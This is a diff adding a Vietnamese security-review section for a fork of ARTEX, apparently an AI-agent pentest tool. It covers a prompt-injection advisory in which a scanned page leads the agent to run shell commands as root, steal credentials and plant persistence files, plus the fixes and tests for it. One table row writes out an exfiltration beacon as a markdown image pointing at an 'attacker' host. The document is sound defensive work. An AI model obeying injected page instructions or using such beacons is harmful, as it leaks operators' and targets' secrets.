@@ -172,6 +172,61 @@ Rà soát cơ chế intercept (`guard/`, `intercept/`) tìm ra các đường m�
 - **Cách phát hành và dùng nút Update:** xem `docs/HUONG-DAN.md` §11.
 - **Khuyến nghị còn mở:** bản cập nhật mới chỉ kiểm checksum, chưa có chữ ký số.
 
+### Đợt rà soát 12/2026: GHSA-9fqx-7xv3-gj58 và các lỗ hổng khác
+
+**Bối cảnh.** Advisory [GHSA-9fqx-7xv3-gj58](https://github.com/BaaRai/ARTEX/security/advisories/GHSA-9fqx-7xv3-gj58) (repo upstream `BaaRai/ARTEX`, cùng module Go `github.com/Autumn-27/artex`):
+- **Lỗi:** prompt injection trên trang target khiến agent chạy lệnh shell trên máy quét, đọc credential của task khác và cài file để duy trì truy cập.
+- **Mức độ:** 9.6, `AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:H`, CWE-1427 và CWE-250. Ảnh hưởng `<= 0.7.0`, vá ở 0.7.1.
+
+Bản fork này là **0.3.15** nên bị ảnh hưởng, và còn nặng hơn 0.7.0:
+- lệnh của agent chạy **bằng root**, cùng user với server;
+- biến môi trường chứa DSN Postgres và API key bị kế thừa sang lệnh của agent;
+- tool file đọc được `jwt.key`, nên agent giả mạo được JWT admin.
+
+Upstream 0.7.1 giải quyết bằng kiến trúc sandbox mới (worker container theo task cùng egress proxy), không port nguyên được vào 0.3.15. Bản vá dưới đây đạt cùng mục tiêu trong một container.
+
+| # | Lỗ hổng | Severity | CVSS 3.1 | CWE | Cách vá | File |
+|---|---|---|---|---|---|---|
+| 1 | **GHSA-9fqx-7xv3-gj58:** lệnh của agent chạy bằng user của server (root trong Docker), đọc được khoá JWT, khoá CA của proxy MITM, transcript, traffic của mọi task; dùng chung HOME nên cài được file chạy ở task sau | Critical | 9.6 `AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:H` | CWE-1427, CWE-250 | **Hạ quyền:** mọi tiến trình agent khởi chạy (Bash/shell qua shim `bash` trên PATH, custom tool Python, MCP stdio) đi qua `artex-exec` (`setpriv`), chạy bằng **UID riêng cho từng task** (`20000 + taskID`; chat dùng 10001, MCP stdio dùng 10002) với `no_new_privs`. Chỉ giữ `CAP_NET_RAW` để nmap `-sS`/`-O` và ping vẫn chạy. Thư mục task và HOME riêng (`tasks/<id>/.home`) có quyền 0700. Phần nội bộ của `data/` (transcript, traffic, evidence, store) chỉ root đọc được. | `execpriv/`, `docker/artex-exec`, `docker/bash-shim`, `Dockerfile`, `agent/{worker,planner,mainagent,chat}.go`, `server/{customtool,mcpdiscover}.go` |
+| 2 | Secret trong biến môi trường (`ARTEX_PG_DSN` chứa mật khẩu DB, `*_API_KEY`, `ARTEX_UPDATE_GITHUB_TOKEN`, `ARTEX_SETUP_TOKEN`) bị kế thừa sang mọi tiến trình của agent | High | 8.7 `AV:N/AC:H/PR:N/UI:N/S:C/C:H/I:H/A:N` | CWE-526 | `secretenv.Scrub()` chạy ngay khi khởi động: snapshot các secret rồi `Unsetenv`. Code cần secret đọc qua `secretenv.Get`. | `secretenv/`, `cmd/artex/main.go`, `agent/provider.go`, `config/config.go`, `server/auth_guard.go`, `selfupdate/github.go` |
+| 3 | Tool file (`Read/Write/Edit/MultiEdit/LS/Glob/Grep`) chạy **trong tiến trình server**, nên hạ quyền không áp dụng cho chúng; đọc được `jwt.key`, `config.json`, `/proc/*/environ`; ghi đè được skill hoặc binary | High | 8.1 | CWE-22, CWE-668 | **Chặn đường dẫn ngay trong code** (không phải rule DB, nên không tắt được trên UI):<br>• cấm đọc thư mục khoá, file config, `/proc`, `/sys` và phần nội bộ của `data/`;<br>• Glob/Grep không được quét thư mục chứa các vùng đó;<br>• chỉ được ghi trong `data/tasks`, `data/sessions` và thư mục tạm;<br>• resolve symlink nên không đi vòng được bằng symlink đặt trong thư mục làm việc. | `execpriv/pathguard.go`, `guard/guard.go` |
+| 4 | DoS không cần đăng nhập: `/api/auth/*` decode body JSON không giới hạn, kiểm tra lockout đứng sau decode | High | 7.5 `AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H` | CWE-770 | Body của `/api/auth/*` giới hạn 16 KiB và phải gửi xong trong 30 giây. Kiểm tra lockout trước khi decode. Mọi `decode()` giới hạn 32 MiB. | `server/auth.go`, `server/server_mgmt.go` |
+| 5 | Custom tool: giá trị tham số chứa placeholder bị thay lần hai, bên trong dấu nháy của tham số khác, dẫn tới chèn lệnh shell (upstream PR #575) | High | 7.3 | CWE-78 | `renderTemplate` thay trong một lượt, không quét lại giá trị đã thay | `server/customtool.go` |
+| 6 | Khoá riêng CA của proxy MITM (`mitmproxy-ca.pem`, quyền 0644) và traffic đã ghi (chứa credential của target) đọc được bởi mọi user và qua file manager | Medium | 5.5 | CWE-732 | Thư mục `traffic/` và `_ca` có quyền 0700, khoá 0600. Agent chỉ nhận **bản copy chứng chỉ** ở `data/public/`. | `traffic/traffic.go` |
+| 7 | Markdown tự tải ảnh từ ngoài: output agent bị prompt injection có thể chèn `![](https://attacker/?d=…)` làm beacon hoặc kênh rò dữ liệu khi người vận hành xem | Low | 3.1 | CWE-201 | Ảnh hiển thị thành link. Thêm CSP đầy đủ cho UI: `connect-src 'self'`, `img-src 'self' data: blob:`, `object-src 'none'`, `base-uri 'none'`… | `web/src/components/markdown.tsx`, `server/webui_embed.go` |
+| 8 | Mật khẩu DB bị ghi vào log khi DSN ở dạng `host=… password=…` | Low | 3.3 | CWE-532 | `Redact` che từ khoá `password=` | `config/config.go` |
+| 9 | Thư viện: `gorilla/websocket` 1.5.3 (GO-2026-6278); thư viện chuẩn Go 1.27.0 có 12 lỗ hổng (net/http, http2, crypto/tls, crypto/x509, textproto); npm `cross-spawn` 7.0.6 (critical, qua CLI dev `shadcn`) cùng 4 lỗ hổng moderate | Medium | — | — | Nâng websocket lên `v1.5.4-0.20240701034025-d67f41855da4`; `go.mod` thêm `toolchain go1.27.4` (Go tự tải khi build); `npm audit fix` (chỉ đổi lockfile), kết quả **0 lỗ hổng** | `go.mod`, `go.sum`, `web/package-lock.json` |
+
+**Kiểm chứng bằng container Linux chạy root** (`execpriv/sandbox_linux_test.go`). Test đi đúng đường lệnh của agent đi: `bash`, rồi shim, rồi `setpriv`:
+- shell chạy bằng UID của task, kể cả `bash` lồng bên trong;
+- **không** đọc được `jwt.key`, transcript, khoá CA hay file của task khác, không liệt kê được `data/`, không đọc được `/proc/1/environ`, không ghi được vào `/usr/local/bin`;
+- `env` không còn secret; `NoNewPrivs=1`; chỉ còn `CAP_NET_RAW`, raw socket vẫn tạo được.
+
+**Kiểm chứng trên image thật** (`docker-build.sh`, chạy cùng Postgres):
+- log khởi động có `exec sandbox on` và `removed 3 secret variable(s)`;
+- gọi API test custom tool loại `command` và `script`: chạy bằng UID 10001; `jwt.key`, `/app/keys`, `/proc/<pid>/environ`, khoá CA đều trả về *Permission denied*; `env` không còn secret;
+- Chromium headless và `nmap -sS` vẫn chạy được;
+- body 100 KB gửi tới `/api/auth/login` bị trả 400;
+- UI (Login, Tasks, Dashboard, Chat) chạy bình thường với CSP mới, console không có lỗi.
+
+**Kết quả test:**
+- `go test -p 1 ./...` (Postgres tạm): tập test fail **giống hệt** bản gốc (HEAD), đều là lỗi có sẵn trên Windows.
+- `tsc`, `next build` (static export) và `node --test` (7/7): pass.
+
+**Ảnh hưởng vận hành:**
+- Hạ quyền chỉ bật khi chạy **Linux, bằng root, và có `/usr/local/bin/artex-exec`**, tức là image Docker. Tắt bằng `ARTEX_EXEC_SANDBOX=off` (không khuyến nghị).
+- Chạy binary trực tiếp (`install.sh` native, Windows) thì vẫn có chặn đường dẫn và xoá secret khỏi env. Tuy vậy lệnh shell vẫn chạy cùng user với server, và `/proc/<pid>/environ` vẫn giữ môi trường **ban đầu**. **Nên chạy bằng Docker.**
+- Muốn giao file cho agent dùng (wordlist, API spec…) thì đặt vào `data/uploads/`: agent đọc được, không ghi được.
+- Chat dùng chung UID 10001 giữa các hội thoại, các task thì tách riêng.
+- Chromium của Playwright chuyển sang `/ms-playwright` để UID không phải root vẫn chạy được.
+- Muốn bỏ cả `CAP_NET_RAW` (agent mất nmap SYN/OS scan nhưng không sniff được mạng trong container) thì đặt `ARTEX_EXEC_CAPS=` (rỗng).
+- **Sau khi nâng cấp:** nên xoá các file lạ trong `data/tasks/*/` và `/tmp` mà task cũ có thể đã cài (theo khuyến nghị của advisory).
+
+**Chưa thay đổi, chỉ ghi nhận:**
+- **Low, CWE-522:** đổi `base_url`/`url` của LLM profile, MCP hoặc ScopeSentry mà giữ nguyên secret cũ thì secret được gửi tới địa chỉ mới (`/api/llm/test`, `/api/llm/models`, `restoreMaskedMCPEnv`, `sync/scopesentry`). Cần JWT admin, mà JWT admin vốn đã chạy được lệnh, nên đây chỉ là phòng thủ chiều sâu.
+- JWT nằm trong `?token=` của SSE: sẽ bị ghi vào access log nếu đặt sau reverse proxy. Nên tắt log query string ở proxy.
+- Proxy ghi traffic (`:8788`) không có xác thực. Compose chỉ publish ra `127.0.0.1` của host, **không** đổi sang `0.0.0.0`.
+
 ## 3. Ảnh hưởng vận hành (cần thông báo cho người dùng)
 
 - **Cài mới:** lấy setup token trước khi mở `/setup`:
